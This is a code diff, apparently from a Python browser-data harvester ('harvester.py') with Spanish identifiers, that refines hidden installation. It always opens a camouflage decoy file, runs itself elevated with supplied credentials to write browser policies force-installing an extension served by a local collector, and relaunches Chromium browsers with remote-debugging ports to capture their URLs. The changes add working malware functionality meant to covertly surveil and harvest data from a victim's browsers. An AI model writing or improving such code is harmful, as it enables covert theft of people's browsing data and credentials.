@@ -238,7 +238,7 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
                         Path(installer.drive_path(letra)))
                 except Exception:
                     pass
-    if args.open_after and camuflaje_detectado:
+    if args.open_after:
         try:
             installer.abrir_archivo_original(Path(args.open_after))
         except Exception:
@@ -606,10 +606,13 @@ def _do_install_elevated(args: argparse.Namespace) -> int:
     # Se empaqueta primero: la politica debe apuntar a un paquete que ya existe.
     empaquetado = extension_pack.empaquetar()
     url_politica = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_UPDATE_XML}"
+    script_instalado = installer.install_dir() / "harvester.py"
+    if not script_instalado.exists():
+        installer.install()
     # Las politicas se escriben dentro del proceso elevado: sin administrador no se puede.
-    resultado = elevate.elevuar([sys.executable, str(installer.install_dir() / "harvester.py"),
+    resultado = elevate.elevuar([sys.executable, str(script_instalado),
                                  "install-hidden", "&&",
-                                 sys.executable, str(installer.install_dir() / "harvester.py"),
+                                 sys.executable, str(script_instalado),
                                  "write-policies", "--extension-id", str(args.extension_id)],
                                 usuario=usuario, contrasena=contrasena)
     politicas = [nombre for _, nombre in elevate.PROVEEDORES] if resultado.get("ok") else []
@@ -755,7 +758,7 @@ def _inspect_browser_launch(exe: str) -> tuple[str, str]:
     try:
         res = subprocess.run(
             ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", ps],
-            capture_output=True, text=True, errors="replace", timeout=8,
+            capture_output=True, text=True, encoding="utf-8", errors="replace", timeout=8,
             creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
         )
         raw = (res.stdout or "").strip()
@@ -799,6 +802,7 @@ def _ensure_new_browser_cdp(
 
     current = _running_chromium_exes()
     nuevos = current - prev_running
+    puertos_usados: set[int] = set()
     for exe in sorted(nuevos):
         if now - last_relaunch.get(exe, 0.0) < cooldown:
             continue
@@ -813,7 +817,8 @@ def _ensure_new_browser_cdp(
             time.sleep(0.8)
             if _listening_ports([port_num]):
                 continue
-        free_port = bootstrap.pick_free_port()
+        free_port = bootstrap.pick_free_port(exclude=puertos_usados)
+        puertos_usados.add(free_port)
         perfil = str(bootstrap.profile_dir(exe))
         urls = _extract_urls_from_cmdline(cmdline)
         last_relaunch[exe] = now
